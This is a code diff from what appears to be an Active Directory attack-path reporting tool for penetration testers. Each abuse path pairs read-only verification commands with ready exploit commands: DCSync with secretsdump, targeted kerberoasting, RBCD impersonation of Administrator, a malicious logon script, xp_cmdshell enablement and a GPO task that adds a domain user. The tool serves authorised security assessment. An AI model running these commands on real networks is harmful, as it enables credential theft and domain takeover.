+            _vl(
+                "Read-only lookup of the object's owner via its security descriptor.",
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
+                    "{target_identity} --attr nTSecurityDescriptor"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Grant yourself full control over the object you own, then abuse it.",
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> add genericAll "
+                    "{target_identity} <user>"
+                ),
+            ),
+            _xl(
+                "The same grant with the ACE editor.",
+                (
+                    "dacledit.py -action write -rights FullControl -principal <user> -target "
+                    "{target_identity} {domain}/<user>:<password>"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Dacl",
+                "url": "https://www.thehacker.recipes/ad/movement/dacl",
+            },
+        ),
+    },
+    "allextendedrights": {
+        "verify": (
+            _vw(
+                (
+                    "List the ACEs that grant All-Extended-Rights (ObjectType all-zeros GUID with "
+                    "the ExtendedRight bit) over the object."
+                ),
+                (
+                    "{target_dn_resolution}\n"
+                    "(Get-Acl \"AD:$dn\").Access |\n"
+                    "  Where-Object { $_.ActiveDirectoryRights -match 'ExtendedRight' -and "
+                    "$_.ObjectType -eq '00000000-0000-0000-0000-000000000000' } |\n"
+                    "  Select-Object IdentityReference, ActiveDirectoryRights"
+                ),
+            ),
+            _vl(
+                "Read-only ACL analysis of who holds extended rights over the object.",
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
+                    "{target_identity} --attr nTSecurityDescriptor"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Target USER. Reset the password using the extended right.",
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> set password "
+                    "{target_identity} 'Newp@ss123!'"
+                ),
+            ),
+            _xl(
+                "Target COMPUTER. Read its LAPS local-admin password.",
+                "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --module laps",
+            ),
+            _xl(
+                "Target DOMAIN object. The set includes the replication rights (DCSync)",
+                "impacket-secretsdump -just-dc {domain}/<user>:<password>@{dc_ip}",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Dacl",
+                "url": "https://www.thehacker.recipes/ad/movement/dacl",
+            },
+        ),
+    },
+    "writespn": {
+        "verify": (
+            _vw(
+                (
+                    "List which principals can WRITE the servicePrincipalName property of the "
+                    "target account."
+                ),
+                (
+                    "(Get-Acl \"AD:$((Get-ADUser {target_identity}).DistinguishedName)\").Access |\n"
+                    "  Where-Object { $_.ActiveDirectoryRights -match 'WriteProperty' -and\n"
+                    "    ($_.ObjectType -eq 'f3a64788-5306-11d1-a9c5-0000f80367c1' -or\n"
+                    "     $_.ObjectType -eq '00000000-0000-0000-0000-000000000000') } |\n"
+                    "  Select-Object IdentityReference, ActiveDirectoryRights"
+                ),
+            ),
+            _vl(
+                "Read-only ACL analysis of who can write the SPN of the target account.",
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
+                    "{target_identity} --attr nTSecurityDescriptor"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Add an SPN to the target, then roast it, then clean up.",
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> set object "
+                    "{target_identity} servicePrincipalName -v 'fake/svc'\n"
+                    "impacket-GetUserSPNs {domain}/<user>:<password> -dc-ip {dc_ip} -request-user "
+                    "{target_identity} -outputfile roast.txt\n"
+                    "hashcat -m 13100 roast.txt wordlist.txt\n"
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> set object "
+                    "{target_identity} servicePrincipalName -v ''"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Targeted Kerberoasting",
+                "url": "https://www.thehacker.recipes/ad/movement/dacl/targeted-kerberoasting",
+            },
+        ),
+    },
+    "writeaccountrestrictions": {
+        "verify": (
+            _vw(
+                (
+                    "List who can write the account-restrictions property set on the computer "
+                    "object, and read the current RBCD attribute."
+                ),
+                (
+                    "(Get-Acl \"AD:$((Get-ADComputer {target_identity}).DistinguishedName)\").Access "
+                    "|\n"
+                    "  Where-Object { $_.ObjectType -eq '4c164200-20c0-11d0-a768-00aa006e0529' }\n"
+                    "Get-ADComputer {target_identity} -Properties "
+                    "msDS-AllowedToActOnBehalfOfOtherIdentity"
+                ),
+            ),
+            _vl(
+                "Read-only ACL analysis of who can write account restrictions on the computer.",
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
+                    "{target_identity} --attr nTSecurityDescriptor"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Point the target computer's RBCD attribute at a controlled account, then "
+                    "impersonate a privileged user to a service on the target."
+                ),
+                (
+                    "impacket-rbcd -delegate-from '<new_computer>$' -delegate-to '{target_identity}' "
+                    "-action write {domain}/<user>:<password>\n"
+                    "impacket-getST -spn cifs/{target_hostname} -impersonate Administrator -dc-ip "
+                    "{dc_ip} {domain}/'<new_computer>$':<machine_pass>"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: RBCD",
+                "url": "https://www.thehacker.recipes/ad/movement/kerberos/delegations/rbcd",
+            },
+        ),
+    },
+    "writelogonscript": {
+        "verify": (
+            _vw(
+                (
+                    "Read the target's current logon script and list who can WRITE the scriptPath "
+                    "attribute."
+                ),
+                (
+                    "Get-ADUser {target_identity} -Properties scriptPath | Select-Object "
+                    "SamAccountName, scriptPath\n"
+                    "(Get-Acl \"AD:$((Get-ADUser {target_identity}).DistinguishedName)\").Access |\n"
+                    "  Where-Object { $_.ActiveDirectoryRights -match 'WriteProperty' } |\n"
+                    "  Select-Object IdentityReference, ObjectType"
+                ),
+            ),
+            _vl(
+                "Read-only lookup of the target's logon script and object ACL.",
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
+                    "{target_identity} --attr scriptPath"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Set the target's logon script to a payload the workstation will run. (place "
+                    "evil.bat on \\\\{domain}\\NETLOGON, then wait for {target} to log on)"
+                ),
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> set object "
+                    "{target_identity} scriptPath -v 'evil.bat'"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Dacl",
+                "url": "https://www.thehacker.recipes/ad/movement/dacl",
+            },
+        ),
+    },
+    "privilegedgroupcontrol": {
+        "verify": (
+            _vw(
+                (
+                    "List the effective (recursive) membership of the terminal privileged group "
+                    "and confirm every member belongs there. Repeat for Enterprise Admins and "
+                    "BUILTIN\\Administrators."
+                ),
+                (
+                    "Get-ADGroupMember -Identity 'Domain Admins' -Recursive |\n"
+                    "  Select-Object name, objectClass, distinguishedName"
+                ),
+            ),
+            _vl(
+                "Read-only enumeration of the privileged group's membership over LDAP.",
+                "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --groups 'Domain Admins'",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Membership IS the control. Confirm and, if warranted, exercise it. List the "
+                    "privileged group's members (nested included)"
+                ),
+                "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --groups 'Domain Admins'",
+            ),
+            _xl(
+                (
+                    "As a member, control of the target follows directly (e.g. reset a password, "
+                    "or DCSync the domain)"
+                ),
+                "impacket-secretsdump -just-dc {domain}/<user>:<password>@{dc_ip}",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Bloodhound",
+                "url": "https://www.thehacker.recipes/ad/recon/bloodhound",
+            },
+        ),
+    },
+    "spnjack": {
+        "verify": (
+            _vw(
+                (
+                    "Identify accounts configured for constrained delegation with protocol "
+                    "transition (the SPN-jack prerequisite)"
+                ),
+                (
+                    "Get-ADObject -LDAPFilter "
+                    "'(&(msDS-AllowedToDelegateTo=*)(userAccountControl:1.2.840.113556.1.4.803:=16777216))' "
+                    "-Properties msDS-AllowedToDelegateTo, servicePrincipalName |\n"
+                    "  Select-Object Name, msDS-AllowedToDelegateTo"
+                ),
+            ),
+            _vw(
+                "Confirm SPN uniqueness: a duplicate SPN is the jack.",
+                "setspn -Q cifs/{target_hostname}",
+            ),
+            _vl(
+                (
+                    "Read-only enumeration of constrained-delegation-with-protocol-transition "
+                    "accounts."
+                ),
+                "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --trusted-for-delegation",
+            ),
+        ),
+        "exploit": (
+            _xl(
+                "Move the delegated SPN onto the target, then S4U to it as a privileged user.",
+                (
+                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> set object "
+                    "{target_identity} servicePrincipalName -v 'cifs/{target_hostname}'\n"
+                    "impacket-getST -spn cifs/{target_hostname} -impersonate Administrator -dc-ip "
+                    "{dc_ip} {domain}/<delegating-account>:<password>"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Delegations",
+                "url": "https://www.thehacker.recipes/ad/movement/kerberos/delegations",
+            },
+        ),
+    },
+    "crossorgtgtdelegation": {
+        "verify": (
+            _vw(
+                (
+                    "Inspect the forest trust for TGT delegation (a trust with delegation enabled "
+                    "is the exposure). TGTDelegation = True on an inbound or bidirectional forest "
+                    "trust is the flag."
+                ),
+                (
+                    "Get-ADTrust -Filter * |\n"
+                    "  Select-Object Name, Direction, ForestTransitive, TGTDelegation, "
+                    "SIDFilteringForestAware"
+                ),
+            ),
+            _vl(
+                "Read-only enumeration of the forest trusts and their attributes.",
+                (
+                    "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --query "
+                    "'(objectClass=trustedDomain)' 'trustAttributes trustDirection'"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Coerce a trusting-forest DC to authenticate, capturing its forwardable TGT, "
+                    "then replicate the trusting forest with it."
+                ),
+                (
+                    "impacket-getST -u2u -impersonate 'DC$@<trusting-domain>' -spn "
+                    "'host/<trusted-host>' -k -no-pass <trusted-domain>/<user>\n"
+                    "impacket-secretsdump -k -no-pass -just-dc "
+                    "<trusting-domain>/'DC$'@<trusting-dc>"
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Trusts",
+                "url": "https://www.thehacker.recipes/ad/movement/trusts",
+            },
+        ),
+    },
+    "raisechild": {
+        "verify": (
+            _vw(
+                (
+                    "Confirm the forest topology and that intra-forest trusts do not (and "
+                    "structurally cannot) SID-filter: every child is inside the boundary."
+                ),
+                (
+                    "Get-ADForest | Select-Object Name, RootDomain, Domains\n"
+                    "Get-ADTrust -Filter 'IntraForest -eq $true' |\n"
+                    "  Select-Object Name, Direction, SIDFilteringForestAware"
+                ),
+            ),
+            _vl(
+                "Read-only enumeration of the forest's domains and trusts.",
+                (
+                    "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --query "
+                    "'(objectClass=trustedDomain)' 'name trustAttributes'"
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "From a compromised child (krbtgt key in hand), forge an inter-realm ticket "
+                    "carrying the forest-root Enterprise Admins SID history, then replicate the "
+                    "forest root."
+                ),
+                "impacket-raiseChild {domain}/<child_domain_admin>:<password>",
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Trusts",
+                "url": "https://www.thehacker.recipes/ad/movement/trusts",
+            },
+        ),
+    },
+    "mssql_token_theft_escalation": {
+        "verify": (
+            _vw(
+                (
+                    "Identify the SQL Server service account and list the members of the sysadmin "
+                    "role on the instance (the escalation prerequisite)."
+                ),
+                (
+                    "Get-CimInstance Win32_Service -ComputerName {target_hostname} |\n"
+                    "  Where-Object { $_.Name -like 'MSSQL*' } |\n"
+                    "  Select-Object Name, StartName\n"
+                    "Invoke-Sqlcmd -ServerInstance {target_hostname} -Query \"SELECT p.name FROM "
+                    "sys.server_role_members r JOIN sys.server_principals p ON r.member_principal_id = "
+                    "p.principal_id WHERE r.role_principal_id = SUSER_ID('sysadmin');\""
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only check of MSSQL access and privilege for the account (no escalation "
+                    "run)"
+                ),
+                (
+                    "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
+                    "-command \"SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin');\""
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "With MSSQL sysadmin, enable xp_cmdshell and confirm command execution as the "
+                    "service account, then run the token-theft escalation to SYSTEM. The whoami "
+                    "output names the SQL service account."
+                ),
+                (
+                    "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
+                    "-command \"EXEC sp_configure 'show advanced options',1; RECONFIGURE; "
+                    "EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE; EXEC xp_cmdshell 'whoami';\""
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Mssql",
+                "url": "https://www.thehacker.recipes/ad/movement/mssql",
+            },
+        ),
+    },
+    "mssql_seimpersonate_escalation": {
+        "verify": (
+            _vw(
+                (
+                    "Identify the account the SQL Server service runs as. Windows grants service "
+                    "accounts SeImpersonatePrivilege (the escalation prerequisite), and whoami "
+                    "/priv run as that account on the host confirms it."
+                ),
+                (
+                    "Get-CimInstance Win32_Service -ComputerName {target_hostname} |\n"
+                    "  Where-Object { $_.Name -like 'MSSQL*' } |\n"
+                    "  Select-Object Name, StartName"
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only check of MSSQL sysadmin membership for the account (no escalation "
+                    "run)"
+                ),
+                (
+                    "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
+                    "-command \"SELECT IS_SRVROLEMEMBER('sysadmin');\""
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "With MSSQL sysadmin, confirm command execution as the SQL service account "
+                    "(which holds SeImpersonatePrivilege), then run the potato chain. The whoami "
+                    "output shows SeImpersonatePrivilege as Enabled."
+                ),
+                (
+                    "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
+                    "-command \"EXEC sp_configure 'show advanced options',1; RECONFIGURE; "
+                    "EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE; EXEC xp_cmdshell 'whoami /priv';\""
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Mssql",
+                "url": "https://www.thehacker.recipes/ad/movement/mssql",
+            },
+        ),
+    },
+    "mssql_trustworthy_db_escalation": {
+        "verify": (
+            _vw(
+                (
+                    "Find databases that are both TRUSTWORTHY and owned by a sysadmin login: the "
+                    "two conditions that create the escalation."
+                ),
+                (
+                    "Invoke-Sqlcmd -ServerInstance {target_hostname} -Query \"SELECT d.name, "
+                    "d.is_trustworthy_on, sp.name AS owner FROM sys.databases d JOIN "
+                    "sys.server_principals sp ON d.owner_sid = sp.sid WHERE d.is_trustworthy_on = "
+                    "1 AND IS_SRVROLEMEMBER('sysadmin', sp.name) = 1;\""
+                ),
+            ),
+            _vl(
+                (
+                    "Read-only query for TRUSTWORTHY databases owned by a sysadmin (no escalation "
+                    "performed)"
+                ),
+                (
+                    "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
+                    "-command \"SELECT name, is_trustworthy_on FROM sys.databases WHERE "
+                    "is_trustworthy_on = 1;\""
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "In a TRUSTWORTHY database owned by a sysadmin, impersonate dbo to gain "
+                    "effective server sysadmin, then add your own login to the sysadmin role. "
+                    "IS_SRVROLEMEMBER returns 1 once the impersonation holds."
+                ),
+                (
+                    "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
+                    "-command \"USE <trustworthy_db>; EXECUTE AS USER = 'dbo'; "
+                    "SELECT IS_SRVROLEMEMBER('sysadmin'); "
+                    "EXEC sp_addsrvrolemember '<your_login>','sysadmin';\""
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Mssql",
+                "url": "https://www.thehacker.recipes/ad/movement/mssql",
+            },
+        ),
+    },
+    "sqladmin": {
+        "verify": (
+            _vw(
+                (
+                    "List the members of the SQL sysadmin server role and the Windows principals "
+                    "mapped to sysadmin logins."
+                ),
+                (
+                    "Invoke-Sqlcmd -ServerInstance {target_hostname} -Query \"SELECT p.name, "
+                    "p.type_desc FROM sys.server_role_members r JOIN sys.server_principals p ON "
+                    "r.member_principal_id = p.principal_id WHERE r.role_principal_id = "
+                    "SUSER_ID('sysadmin');\""
+                ),
+            ),
+            _vw(
+                "Confirm xp_cmdshell state.",
+                (
+                    "Invoke-Sqlcmd -ServerInstance {target_hostname} -Query \"SELECT name, "
+                    "value_in_use FROM sys.configurations WHERE name = 'xp_cmdshell';\""
+                ),
+            ),
+            _vl(
+                "Read-only check of whether the account is a SQL sysadmin (no command run)",
+                (
+                    "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
+                    "-command \"SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin');\""
+                ),
+            ),
+        ),
+        "exploit": (
+            _xl(
+                (
+                    "Confirm sysadmin, then enable and use xp_cmdshell for OS execution. "
+                    "IS_SRVROLEMEMBER returns 1 for a sysadmin."
+                ),
+                (
+                    "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
+                    "-command \"SELECT IS_SRVROLEMEMBER('sysadmin'); "
+                    "EXEC sp_configure 'show advanced options',1; RECONFIGURE; "
+                    "EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE; EXEC xp_cmdshell 'whoami';\""
+                ),
+            ),
+        ),
+        "references": (
+            {
+                "title": "The Hacker Recipes: Mssql",
+                "url": "https://www.thehacker.recipes/ad/movement/mssql",
+            },
+        ),
+    },
 }
 
 
@@ -9520,6 +11089,9 @@ _RESULTING_STATE_DECLARATIONS: dict[str, str | None] = {
     "adminto": "admin_access",
     "readlapspassword": "admin_access",
     "ntlmv1relayrbcd": "admin_access",
+    # A writable GPO applied to a computer lands as local-administrator access on
+    # it (the item-targeted task creates a local admin), drawn like AdminTo.
+    "gpoimmediatetask": "admin_access",
     "canrdp": "session_access",
     "canpsremote": "session_access",
     "executedcom": "session_access",
@@ -9619,6 +11191,8 @@ def _normalize_object_class(raw: str) -> str:
         return "computer"
     if low in {"domain", "base", "domaindns"} or "domain" == low:
         return "domain"
+    if low == "gpo" or "grouppolicy" in low:
+        return "gpo"
     if "user" in low or "person" in low or "msa" in low or "gmsa" in low:
         return "user"
     return ""
@@ -9657,6 +11231,8 @@ def _typed_object_noun(cls: str, label: str) -> str:
     label heuristic (which preserves the "privileged account" flourish for admin
     names and the existing behaviour on synthetic steps with no node).
     """
+    if cls == "gpo":
+        return _prose.GPO_OBJECT_NOUN
     if cls in {"group", "computer", "domain", "user"}:
         return cls
     return _infer_node_type(label)
@@ -9665,51 +11241,9 @@ def _typed_object_noun(cls: str, label: str) -> str:
 def _acl_abuse_prose(cls: str, target: str) -> tuple[str, str]:
     """The object-class-aware abuse CLAUSE (long) + compact phrase (short).
 
-    Client-facing PROSE — vendor-neutral (no offensive-tool names; technique names
-    like Shadow Credentials / DCSync are allowed, as elsewhere in the catalog).
-    Resolved with the display ``target`` already substituted.
+    The copy lives in :mod:`attack_step_prose` (report-language aware).
     """
-    if cls == "group":
-        return (
-            f"Because {target} is a security group, the abuse is to add a principal "
-            "the attacker controls as a member of the group and inherit every right "
-            f"the group's membership confers, which leads to compromise of the "
-            f"access {target} grants.",
-            "enabling takeover by adding a controlled principal to the group",
-        )
-    if cls == "computer":
-        return (
-            "The source can write Shadow Credentials (msDS-KeyCredentialLink) to "
-            f"obtain a certificate and authenticate as {target}, or configure "
-            "resource-based constrained delegation to impersonate a privileged user "
-            f"to it, either of which leads to full compromise of {target}.",
-            "enabling takeover via Shadow Credentials or resource-based constrained delegation",
-        )
-    if cls == "domain":
-        return (
-            "The source can grant itself the directory-replication rights "
-            "(DS-Replication-Get-Changes and DS-Replication-Get-Changes-All) on the "
-            "domain object and then chain a DCSync to replicate every secret in the "
-            "directory, krbtgt included, which leads to full domain compromise.",
-            "enabling a DCSync of the entire directory",
-        )
-    if cls == "user":
-        return (
-            "The source can reset the target's password, add Shadow Credentials "
-            "(msDS-KeyCredentialLink) to obtain a PKINIT certificate, or set a "
-            "servicePrincipalName to make the account kerberoastable, any of which "
-            f"leads to full compromise of {target}.",
-            "enabling takeover via a password reset, Shadow Credentials or a servicePrincipalName",
-        )
-    # Unknown object class — describe every avenue honestly, assert no single class.
-    return (
-        f"The abuse depends on {target}'s object class: a group is taken over by "
-        "adding a controlled principal as a member; a user by resetting its password "
-        "or adding Shadow Credentials; a computer by adding Shadow Credentials or "
-        f"resource-based constrained delegation; the domain object by granting DCSync "
-        f"replication rights. Any of these leads to compromise of {target}.",
-        "enabling takeover of the target object",
-    )
+    return _prose.acl_abuse_prose(cls, target)
 
 
 def _acl_abuse_exploit_items(cls: str) -> list[dict[str, str]]:
@@ -9726,11 +11260,7 @@ def _acl_abuse_exploit_items(cls: str) -> list[dict[str, str]]:
     shadow = {
         "platform": "linux",
         "audience": "pentester",
-        "intro": (
-            "Write a key credential to {target} (Shadow Credentials) and "
-            "authenticate as it with PKINIT. The tool removes the key it added "
-            "once it has recovered the account's NT hash."
-        ),
+        "intro": _prose.acl_abuse_intro("shadow"),
         "command": (
             "certipy shadow auto -k -dc-host {dc_fqdn} -dc-ip {dc_ip} "
             "-u {executing_principal}@{domain} -p '<password>' -account {target_identity}"
@@ -9739,10 +11269,7 @@ def _acl_abuse_exploit_items(cls: str) -> list[dict[str, str]]:
     add_member = {
         "platform": "linux",
         "audience": "pentester",
-        "intro": (
-            "Add the principal you control to {target}, then request a new "
-            "ticket so the membership is part of it."
-        ),
+        "intro": _prose.acl_abuse_intro("add_member"),
         "command": f"{_BLOODYAD_AS_EXECUTOR} add groupMember {{target_identity}} {{executing_principal}}",
     }
     if cls == "group":
@@ -9753,12 +11280,7 @@ def _acl_abuse_exploit_items(cls: str) -> list[dict[str, str]]:
             {
                 "platform": "linux",
                 "audience": "pentester",
-                "intro": (
-                    "Where PKINIT is not available, configure resource-based "
-                    "constrained delegation from an account you control to {target} "
-                    "instead, then request a service ticket to the host as a "
-                    "privileged user."
-                ),
+                "intro": _prose.acl_abuse_intro("rbcd"),
                 "command": f"{_BLOODYAD_AS_EXECUTOR} add rbcd {{target_identity}} {{executing_principal}}",
             },
         ]
@@ -9767,12 +11289,22 @@ def _acl_abuse_exploit_items(cls: str) -> list[dict[str, str]]:
             {
                 "platform": "linux",
                 "audience": "pentester",
-                "intro": (
-                    "Grant the principal you control the two directory "
-                    "replication rights on the domain object, then replicate the "
-                    "domain secrets with them."
-                ),
+                "intro": _prose.acl_abuse_intro("dcsync"),
                 "command": f"{_BLOODYAD_AS_EXECUTOR} add dcsync {{executing_principal}}",
+            }
+        ]
+    if cls == "gpo":
+        return [
+            {
+                "platform": "linux",
+                "audience": "pentester",
+                "intro": _prose.acl_abuse_intro("gpo_task"),
+                "command": (
+                    "pygpoabuse '{domain}/{executing_principal}:<password>' "
+                    "-gpo-id {target_identity} -command "
+                    "'net user <u> <pw> /add /domain' -taskname ADscanTask "
+                    "-filter-computer <one-target-computer>"
+                ),
             }
         ]
     if cls == "user":
@@ -9781,11 +11313,7 @@ def _acl_abuse_exploit_items(cls: str) -> list[dict[str, str]]:
             {
                 "platform": "linux",
                 "audience": "pentester",
-                "intro": (
-                    "Where PKINIT is not available, reset the password of {target} "
-                    "instead. This changes the account's real password, so agree "
-                    "it with the account owner first."
-                ),
+                "intro": _prose.acl_abuse_intro("reset_password"),
                 "command": (
                     f"{_BLOODYAD_AS_EXECUTOR} set password {{target_identity}} '<new_password>'"
                 ),
@@ -9794,14 +11322,8 @@ def _acl_abuse_exploit_items(cls: str) -> list[dict[str, str]]:
     # Unknown object class: both avenues, so the reader picks the one that
     # matches the target.
     return [
-        {**add_member, "intro": "If {target} is a group, add the principal you control as a member."},
-        {
-            **shadow,
-            "intro": (
-                "If {target} is a user or computer, write a key credential to it "
-                "(Shadow Credentials) and authenticate as it with PKINIT."
-            ),
-        },
+        {**add_member, "intro": _prose.acl_abuse_intro("unknown_group")},
+        {**shadow, "intro": _prose.acl_abuse_intro("unknown_account")},
     ]
 
 
@@ -9819,261 +11341,16 @@ def _acl_remediation_fragments(
 ) -> dict[str, str]:
     """Object-class-aware REMEDIATION fragments for the ACL-control overlays.
 
-    The residual of the object-class narrative fix: the remediation prose that
-    enumerates the sub-rights a full-control / write ACE carries must name the
-    ones that apply to the TARGET's object class, never the user/computer-only
-    primitives (password reset / Shadow Credentials / servicePrincipalName /
-    script-path) when the target is a security GROUP — whose only ACL abuse is
-    AddMember / write-member — nor the group-only advice when it is a user.
-
-    Returned FULLY substituted (``target_dn`` / ``netbios_domain`` already
-    spliced in), because the caller inserts each value as a placeholder VALUE
-    that ``str.format`` does not re-expand — a nested ``{token}`` would survive
-    verbatim into the client deliverable.
-
-    Client-facing prose: native Microsoft / dsacls only, vendor-neutral, and
-    deep (real object DN + before/after + a scoped alternative).
+    The remediation prose that enumerates the sub-rights a full-control / write
+    ACE carries must name the ones that apply to the TARGET's object class,
+    never the user/computer-only primitives when the target is a security
+    GROUP, nor the group-only advice when it is a user. Returned FULLY
+    substituted (a nested ``{token}`` would survive verbatim into the client
+    deliverable). The copy lives in :mod:`attack_step_prose`.
     """
-    dn = target_dn
-    nb = netbios_domain
-    scoped = f'`dsacls "{dn}" /G "{nb}\\'
-
-    if cls == "group":
-        return {
-            "acl_full_control_rationale": (
-                f"Because {target} is a security group, full control means the holder can add "
-                "any principal it chooses (including itself) as a member and inherit every right "
-                "the group's membership confers, so leaving the ACE in place restores the "
-                "takeover: which is why narrowing it to the exact delegation needed is the fix "
-                "and auditing it is not."
-            ),
-            "acl_scoped_grant_example": (
-                "Use the Delegation of Control wizard, or a scoped ACE such as "
-                f'{scoped}<delegatedGroup>:WP;member"` (write to the `member` attribute only) '
-                "when managing this group's membership is genuinely delegated."
-            ),
-            "acl_inheritance_hardening": (
-                f"Keep {target} out of the organisational units that ordinary delegation applies "
-                "to, and block ACL inheritance on the containers that hold your privileged "
-                "groups, so a future broad grant cannot reach the group by inheritance."
-            ),
-            "genericwrite_attr_rationale": (
-                "GenericWrite over a security group is a takeover because it covers the `member` "
-                "attribute: the holder writes itself (or any principal it controls) into the "
-                "group and inherits every right the group's membership confers. A scoped grant "
-                f'such as {scoped}<group>:WP;description"` gives the delegation an attribute it '
-                "needs and not `member`."
-            ),
-            "genericwrite_written_check": (
-                "Clear anything already written through the ACE before removing it, or the "
-                f'takeover survives the fix. Read the current members: `Get-ADGroupMember "{dn}"` '
-                f'(or `Get-ADObject "{dn}" -Properties member`), then remove any principal that '
-                "was added through the ACE and does not belong with "
-                f'`Remove-ADGroupMember "{dn}" -Members <principal>`.'
-            ),
-            "genericwrite_residue_sweep": (
-                "Sweep for the same exposure elsewhere: "
-                f'`(Get-Acl "AD:\\{dn}").Access | Where-Object {{ $_.ActiveDirectoryRights -match '
-                "'GenericWrite|WriteProperty|GenericAll' -and $_.AccessControlType -eq 'Allow' }`"
-                " lists every principal that can write this group; anything other than Domain "
-                "Admins, Enterprise Admins or SYSTEM is the same finding under a different "
-                "principal."
-            ),
-            "genericwrite_audit": (
-                "Audit the change: Event ID 5136 records the modified access control list on the "
-                "object, and Event ID 4728 / 4729 record additions to and removals from the "
-                "group. Both require DS Access / account-management auditing to be enabled."
-            ),
-        }
-    if cls == "computer":
-        return {
-            "acl_full_control_rationale": (
-                "GenericAll carries key-credential write (Shadow Credentials: a certificate the "
-                "machine account can then authenticate with) and "
-                "msDS-AllowedToActOnBehalfOfOtherIdentity write (resource-based constrained "
-                "delegation) in one ACE, so either one left in place restores the takeover: which "
-                "is why narrowing it is the fix and auditing it is not."
-            ),
-            "acl_scoped_grant_example": (
-                "Use the Delegation of Control wizard, or a scoped ACE such as "
-                f'{scoped}<delegatedGroup>:WP;servicePrincipalName"` when only service-principal '
-                "management is genuinely delegated."
-            ),
-            "acl_inheritance_hardening": (
-                f"Keep {target} out of the organisational units that ordinary delegation applies "
-                "to, so a future broad grant cannot reach the host by inheritance."
-            ),
-            "genericwrite_attr_rationale": (
-                "GenericWrite over a computer is a takeover because two of the attributes it "
-                "covers each hand over the host on their own: msDS-KeyCredentialLink (Shadow "
-                "Credentials: a certificate the machine account can authenticate with) and "
-                "msDS-AllowedToActOnBehalfOfOtherIdentity (which lets another host impersonate "
-                f"any user to this one). A scoped grant such as {scoped}<group>:WP;"
-                'servicePrincipalName"` gives the delegation its attribute and none of those.'
-            ),
-            "genericwrite_written_check": (
-                "Clear anything already written through the ACE before removing it, or the "
-                f"takeover survives the fix. Check the two attributes on {target}: `Get-ADComputer "
-                f'"{dn}" -Properties msDS-KeyCredentialLink, msDS-AllowedToActOnBehalfOfOtherIdentity`. '
-                "A key credential nobody deliberately enrolled or a populated delegation attribute "
-                f'should be cleared with `Set-ADObject "{dn}" -Clear <attribute>`.'
-            ),
-            "genericwrite_residue_sweep": (
-                "Sweep for the same exposure elsewhere: "
-                "`Get-ADObject -LDAPFilter '(msDS-KeyCredentialLink=*)' -Properties "
-                "msDS-KeyCredentialLink | Select-Object DistinguishedName` lists every object "
-                "carrying a key credential, which on a domain that does not use Windows Hello for "
-                "Business should be close to empty."
-            ),
-            "genericwrite_audit": (
-                "Audit the change: Event ID 5136 records the modified access control list and any "
-                "subsequent write to msDS-KeyCredentialLink or "
-                "msDS-AllowedToActOnBehalfOfOtherIdentity on the object. It requires DS Access "
-                "auditing to be enabled on the container."
-            ),
-        }
-    if cls == "domain":
-        return {
-            "acl_full_control_rationale": (
